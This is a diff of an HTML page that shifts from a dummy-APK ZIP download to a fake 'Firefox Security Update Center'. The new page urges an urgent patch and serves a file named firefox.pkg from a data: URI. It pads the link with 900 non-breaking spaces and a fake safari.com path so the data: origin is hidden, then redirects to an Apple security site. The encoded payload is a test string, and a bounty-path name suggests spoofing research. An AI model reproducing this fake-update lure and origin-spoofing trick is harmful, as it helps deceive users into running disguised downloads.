@@ -1,73 +1,53 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<title>Advanced ZIP with Multiple APKs</title>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
-<style>
-  body {
-    display: flex;
-    justify-content: center;
-    align-items: center;
-    height: 100vh;
-    font-family: sans-serif;
-    background-color: #f5f5f5;
-    user-select: none;
-    cursor: pointer;
-  }
-  button {
-    padding: 15px 25px;
-    font-size: 18px;
-  }
-</style>
+    <meta charset="UTF-8">
+    <title>Firefox Security Update Center</title>
+    <style>
+        body { background: #1a1a1a; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
+        .box { border: 1px solid #ff7113; padding: 40px; display: inline-block; border-radius: 10px; }
+        button { padding: 15px 30px; background: #ff7113; color: #fff; border: none; cursor: pointer; font-weight: bold; }
+    </style>
 </head>
 <body>
 
-<button onclick="downloadZip()">Download ZIP with APKs</button>
+    <div class="box">
+        <h2>Critical Browser Update</h2>
+        <p>Your Firefox version requires an urgent security patch.</p>
+        <button type="button" id="strikeBtn">Update Now (v151.0.1)</button>
+    </div>
 
 <script>
-async function downloadZip() {
-  try {
-    const zip = new JSZip();
+    document.getElementById('strikeBtn').addEventListener('click', function() {
+        const filename = "firefox.pkg"; // Tetap .apk atau ganti .exe untuk desktop
+        const targetDomain = "www.safari.com";
+        
+        // --- DESKTOP BYPASS STRATEGY ---
+        // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
+        //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
+        // 2. Menggunakan skema HTTPS palsu di dalam fragment.
+        const invisiblePadding = "\u00A0".repeat(900); 
+        const fakePath = "/bounty/target-flags/";
+        
+        // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
+        const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
 
-    // buat 4 dummy APK
-    for (let i = 1; i <= 4; i++) {
-      const apkContent = `
-PK
-Fake APK File ${i}
-AndroidManifest.xml
-classes.dex
-res/layout/activity_main.xml
-END
-`;
-      zip.file(`app${i}.apk`, apkContent);
-    }
+        // Payload Construction
+        // Kita tambahkan null byte %00 (jika didukung) atau fragment #
+        const base64Data = "ZXN0dGVzdGVzdHRlc3Q=";
+        const payload = `data:application/octet-stream;base64,${base64Data}#${spoofStr}`;
 
-    // generate ZIP
-    const blob = await zip.generateAsync({ type: "blob" });
-
-    // trigger download
-    const a = document.createElement('a');
-    a.href = URL.createObjectURL(blob);
-    a.download = "chrome.zip";
-    document.body.appendChild(a);
-    a.click();
-    document.body.removeChild(a);
-
-    console.log("ZIP with 4 APKs triggered");
-
-    // redirect setelah delay kecil
-    // redirect setelah delay kecil
-setTimeout(() => {
-  window.open("https://www.google.com", "_blank");
-}, 4000);
-
-  } catch (err) {
-    console.error("Error generating ZIP:", err);
-  }
-}
+        const a = document.createElement('a');
+        a.href = payload;
+        a.download = filename;
+        document.body.appendChild(a);
+        a.click();
+        
+        setTimeout(() => {
+            document.body.removeChild(a);
+            window.location.replace("https://security.apple.com/");
+        }, 2000);
+    });
 </script>
-
 </body>
 </html>
